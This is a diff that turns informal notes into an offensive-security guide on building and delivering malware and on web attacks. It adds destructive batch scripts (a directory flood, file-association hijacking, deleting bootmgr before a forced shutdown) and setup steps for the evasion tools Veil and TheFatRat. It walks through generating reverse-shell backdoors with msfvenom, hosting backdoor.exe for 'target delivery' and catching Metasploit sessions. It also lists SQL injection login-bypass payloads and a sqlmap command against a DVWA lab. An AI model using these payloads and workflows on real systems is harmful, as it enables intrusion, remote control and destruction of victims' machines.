+#### Random Directory Flood
+```batch
+@echo off
+:loop
+md %random%
+goto loop
+```
 
-		~/.wine directory create गर्छ
-		basic Windows environment बनाउँछ
-		
-		-=== to fix ==
-		sudo apt update
-		sudo apt install python3-pycryptodome -y
+#### File Association Hijacking
+```batch
+assoc .abc=hack
+ftype hack=notepad.exe
+```
 
-----------------------------------------------
-		create virtual environment for python
-		
-		# Create a virtual environment
-		python3 -m venv ~/veil-env
+#### Rootkit and Recovery Destabilization
+```batch
+@echo off
+cd \
+c:
+attrib -h -r -s bootmgr
+del bootmgr
+shutdown /s /t 0
+```
 
-		# Activate it
-		source ~/veil-env/bin/activate
+### Advanced Payload Development Frameworks
+1. `msfvenom` (Metasploit payload generator)
+2. `msfconsole` (Metasploit listener control)
+3. `Veil-Framework` (Signature-evasion tool)
+4. `TheFatRat` (Antivirus bypass payload compiler)
+5. `Empire` (PowerShell post-exploitation framework)
 
-		# Install dependencies inside venv
-		pip install pycryptodome
+---
 
-		# Run Veil inside this environment
-		python ~/Downloads/git/Veil/Veil.py
-		
-		option :
-		sudo apt install pipx
-		pipx install pycryptodome
-				
------------------------------------------------------------------------------
+## 13. Advanced Installation and Evasion Setup Guides
 
-=================Install: TheFatRat====================
-		git clone https://github.com/Screetsec/TheFatRat.git
-		cd TheFatRat
-		chmod +x setup.sh && ./setup.sh
-		
-	------------------------
-	
-	
-	sudo apt-get purge apg atop bmon libcrypt-dev libtss2-fapi1t64 libvdpau-va-gl1 -y
-	sudo apt-get autoremove -y
-	sudo apt-get install -f -y
-	sudo apt update && sudo apt upgrade -y
-	
-	then run fatrat setup
-	
-	
-	
-====== Creat malware using VEIL==============
+### 1. Veil-Framework Installation
+Veil-Framework allows developers to compile signature-evading binaries.
 
+```bash
+git clone https://github.com/Veil-Framework/Veil.git
+cd Veil/
+./config/setup.sh --force --silent
+```
 
-	1. ---> veil
-Available Tools:
+#### Resolving Wine Dependencies
+Veil utilizes Wine to compile Windows-compatible payloads on Linux.
+```bash
+sudo apt update --fix-missing
+sudo apt update
+sudo apt install wine -y
+```
 
-        1)      Evasion
-        2)      Ordnance
-2. ---> use 1 
+Run Wine initial setup to generate user directories and baseline environment:
+```bash
+winecfg
+```
+* **Action Details:** This initializes the `~/.wine/` configuration tree and maps standard Windows system configurations.
 
-2. ---> list 1 
-2. ---> use  15
-2. ---> set LHost
-	set LPORT
-	set PROCESSOR 1
-	set SLEEP 6
-2. --->  generate
-2. ---> name
--------------------------------------------------
-Make directory: 
-	/var/www/html
-	mkdir download
+#### Resolving Python PyCryptodome Errors
+```bash
+sudo apt update
+sudo apt install python3-pycryptodome -y
+```
 
- -----------------------------------------------
- copy your backdoor to /var/www/html/download
- 
- cp  /var/lib/veil/output/compile/xxxxx.exe /var/www/html/download
- 
- -----------------------------------------------
-   -----Public your kali server--------------
-	
-	service apache2 start
+Alternatively, isolate Python environments to avoid dependency conflicts:
+```bash
+# Create a Python Virtual Environment
+python3 -m venv ~/veil-env
 
-go to Target machine and download virus fro your kali ip addr [192.168.xx.xxx/download
-	run 
-------------------------------------------
+# Activate Virtual Environment
+source ~/veil-env/bin/activate
 
-make listner:
+# Install pycryptodome inside environment
+pip install pycryptodome
 
-	msfconsole -r paste.rc file from veil
-	
-	(ctrl) if loading only 
---->  sessions
---->  sessions -i 1 
----> shell
---->  sysinfo
---->  help
+# Run Veil with active environmental variables
+python ~/Downloads/git/Veil/Veil.py
+```
 
-	
-	
-	msf exploit(multi/handler) > sessions -i 1
-	
-	
-	background
-	
-	sessions
-	....
-	
+Using Pipx for isolated execution:
+```bash
+sudo apt install pipx
+pipx install pycryptodome
+```
 
-================TheFatRat====================
-	
-	
-	--> fatrat
-	--> [1] (create backdoor with msfvenom)
-	--> [2]  WINDOWS >> FatRat.exe
-	--> set LHOST : 192.....
-	--> set LPORT : 5555
-	---> file name: runme
-	---> choose payload: [ 2 ] windows/shell/reverse_tcp 
-	location is (/root/Fatrat_Generated/newmal.exe)
-	
-==========msfvenom=========================
-go to your correct path eg. /home/kali/Downloads/msfvenom
+### 2. TheFatRat Installation
+TheFatRat compiles custom Trojan horse payloads with advanced backdoors.
 
+```bash
+git clone https://github.com/Screetsec/TheFatRat.git
+cd TheFatRat
+chmod +x setup.sh && ./setup.sh
+```
+
+#### Fixing Dependency Conflicts during Setup
+```bash
+# Safely purge conflicting libraries
+sudo apt-get purge apg atop bmon libcrypt-dev libtss2-fapi1t64 libvdpau-va-gl1 -y
+sudo apt-get autoremove -y
+sudo apt-get install -f -y
+sudo apt update && sudo apt upgrade -y
+
+# Restart FatRat installation
+./setup.sh
+```
+
+---
+
+## 14. Payload Generation and Delivery Workflows
+
+### Generating Payloads using Veil-Evasion
+```text
+1. Execute the command: veil
+2. Select 1) Evasion from available menus
+3. View payload choices using command: list
+4. Choose payload index: use 15
+5. Configure target parameters:
+   set LHOST <attacker_ip>
+   set LPORT <listener_port>
+   set PROCESSOR 1
+   set SLEEP 6
+6. Execute compilation: generate
+7. Provide output filename.
+```
+
+### Hosting and Publicizing Local Kali Servers
+Deliver compiled files to targets by spinning up a local Apache web service.
+
+```bash
+# Create structured download directories
+mkdir -p /var/www/html/download
+
+# Copy compiled backdoor to web directory
+cp /var/lib/veil/output/compiled/backdoor.exe /var/www/html/download/
+
+# Start Apache HTTP Server
+service apache2 start
+```
+* **Target Delivery:** Direct target browser to download link: `http://<kali_ip_address>/download/backdoor.exe`.
+
+### Setting up a Metasploit Handler Listener
+```msf
+msfconsole -r listener.rc
+```
+Inside the terminal if the session lags:
+```msf
+msf6 > sessions
+msf6 > sessions -i 1
+meterpreter > sysinfo
+meterpreter > help
+```
+
+### Payload Generation using TheFatRat
+```text
+1. Execute the tool: fatrat
+2. Select [1] (Create backdoor with msfvenom)
+3. Choose platform target: [2] WINDOWS >> FatRat.exe
+4. Set Listener IP: set LHOST <attacker_ip>
+5. Set Listener Port: set LPORT 5555
+6. Provide build name: runme
+7. Choose target payload template: [2] windows/shell/reverse_tcp
+8. Completed payload is output to: /root/Fatrat_Generated/newmal.exe
+```
+
+### Payload Generation using MSFVenom
+```bash
 msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.88.133 LPORT=4444 -e x86 -i 5 -f exe -o test.exe
+```
 
--------------------------------------------------
+### Social Engineering Toolkit (SET) & Pandoc
+```bash
+# Convert documents using pandoc converter
+apt install pandoc -y
 
+# Locate missing target mail templates and PDF profiles
+/root/.set/
+```
 
-==========Social Engineering tool====================
+---
 
+## 15. Web Application Penetration Testing
 
--->
+### Attack Vectors
+* **SQL Injection (SQLi):** Exploiting input validation flaws to submit database queries.
+* **Cross-Site Scripting (XSS):** Injecting client-side malicious scripts into web pages viewed by other users.
+* **Brute-Force Attack:** Systematically guessing authentication credentials.
+* **DDoS (Distributed Denial of Service):** Exhausting server bandwidth or CPU resources with botnet nodes.
+* **MITM (Man-in-the-Middle):** Intercepting, relaying, or altering communications between client and server.
 
+### SQLi Core Mechanics
+An SQL injection vulnerability can exist when developer queries build dynamic SQL commands using unsanitized variables:
+$$\text{Query Condition: } \texttt{variable = input\_string}$$
 
-========pandoc===============
-(convertoor) 
+#### Verification Test
+Inject a single quote (`'`) to disrupt the query parser syntax structure and verify if database returns errors:
+```sql
+SELECT * FROM products WHERE id = '1''
+```
 
----> apt install pandoc--------
-
-
-	maw.Pdf location if email not setn!
-	
-	/root/.set/
-	
---------------------------------------------------------
-
-Web Application Hacking 
------------------------
-
-Injections
------------
-SQL (Structured Based Query Language) Injection
-Condition: 
-	variable = number
-	login=1
-	item=1
-	
-.............'
-
-
-
-XSS (Cross site scripting)
-
-
-Burte force attack
-
-DDOS
-
-MITM
-
-========DVWA==========
-
-service apache2 start  = run server
-service mysql start  = run database from local machine
-
-Sustom commenting vectors 
--- -
---+-
---/-
-
------Payloads-------
+#### Login Bypass Payloads
+```sql
 ' or 1=1#
-
 '1' or '1' = '1'
 '1' or '0' = '1'
 '0' or '1' = '1'
+```
 
+#### Custom Commenting Syntax Vectors
+Ensure the SQL parser disregards trailing query clauses after the injection:
+* `-- -`
+* `--+-`
+* `--/-`
 
-sqlmap------------
+---
 
+## 16. DVWA and SQLMap Automated Testing
 
-"http://192.168.88.133/DVWA/vulnerabilities/sqli/?id=&Submit=Submit#" --cookie="PHPSESSID=f4ed778d7426c2c16ef6cab4f08110a2; security=low"
-	
+### Damn Vulnerable Web Application (DVWA) Lab Environment
+Start the core database and web services:
+```bash
+service apache2 start
+service mysql start
+```
 
+### Automated Injection Diagnostics with SQLMap
+Submit target application HTTP headers, target URLs, and authentication cookies to automate extraction.
 
-replaced with = : ---> =
-		, ----> ;
-
-		--level=5 --risk=3 --dbs
+```bash
+sqlmap -u "http://192.168.88.133/DVWA/vulnerabilities/sqli/?id=&Submit=Submit#" \
+       --cookie="PHPSESSID=f4ed778d7426c2c16ef6cab4f08110a2; security=low" \
+       --level=5 --risk=3 --dbs
+```
+* **Cookie Parameter Format:** Note that URL parameters and query arguments must be structured identically to browser requests, separating keys with standard syntax (e.g., replacing commas with semicolons).
